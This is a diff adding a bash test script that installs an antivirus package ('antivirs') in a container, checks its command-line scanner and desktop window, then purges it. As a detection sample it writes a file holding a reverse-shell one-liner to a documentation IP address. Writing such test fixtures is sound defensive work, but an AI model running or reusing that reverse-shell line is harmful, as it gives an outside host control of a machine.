@@ -1,0 +1,41 @@
+#!/bin/bash
+# Installs the .deb in a clean container, runs both programs as an ordinary user, and removes it again.
+# usage: test-package.sh <file.deb>    (as root; changes the system, so only in a container)
+set -euo pipefail
+deb="$(realpath "$1")"; export DEBIAN_FRONTEND=noninteractive
+step() { echo "--- $*"; }
+
+step "install"
+apt-get update -qq
+apt-get install -y -qq --no-install-recommends "$deb" > /tmp/apt.log 2>&1 || { tail -40 /tmp/apt.log; exit 1; }
+dpkg -V antivirs
+missing="$(find /usr/lib/antivirs -name '*.so' ! -name 'libcoreclrtraceptprovider.so' -exec ldd {} + 2>/dev/null | grep 'not found' || true)"
+[ -z "$missing" ] || { echo "$missing"; exit 1; }
+
+step "command line"
+useradd -m tester
+as() { runuser -u tester -- env HOME=/home/tester LANG=C.UTF-8 "$@"; }
+as antivirs-cli | grep -q 'antivirs-cli scan'
+mkdir /home/tester/Downloads
+printf '#!/bin/bash\nbash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n' > /home/tester/Downloads/update.sh
+chown -R tester: /home/tester/Downloads
+code=0; as antivirs-cli scan /home/tester/Downloads || code=$?; [ $code -eq 2 ]
+code=0; as antivirs-cli scan /usr/lib/antivirs /usr/bin || code=$?; [ $code -eq 0 ]
+
+step "desktop"
+apt-get install -y -qq --no-install-recommends xvfb x11-utils desktop-file-utils > /tmp/apt.log 2>&1 || { tail -40 /tmp/apt.log; exit 1; }
+desktop-file-validate /usr/share/applications/antivirs.desktop
+Xvfb :7 -screen 0 1280x860x24 -nolisten tcp > /dev/null 2>&1 & sleep 2
+as env DISPLAY=:7 antivirs > /tmp/gui.log 2>&1 &
+for _ in $(seq 30); do sleep 1; DISPLAY=:7 xwininfo -root -tree 2>/dev/null | grep -q '"antiVirs"' && shown=1 && break; done
+sleep 3; cat /tmp/gui.log
+[ "${shown:-}" = 1 ] && pgrep -u tester -x antivirs > /dev/null
+code=0; as env DISPLAY=:7 timeout 10 antivirs || code=$?; [ $code -eq 0 ]    # a second start only shows the first one
+! grep -q unhandled /home/tester/.local/share/antiVirs/app.log 2>/dev/null
+pkill -u tester -x antivirs; sleep 1
+
+step "remove"
+apt-get purge -y -qq antivirs > /dev/null 2>&1
+left="$(find / -xdev -iname '*antivirs*' -not -path '/proc/*' -not -path '/home/*' -not -path "$(dirname "$deb")/*" -not -path '/var/cache/*' -not -path '/var/log/*' 2>/dev/null || true)"
+[ -z "$left" ] || { echo "left behind: $left"; exit 1; }
+echo "OK"
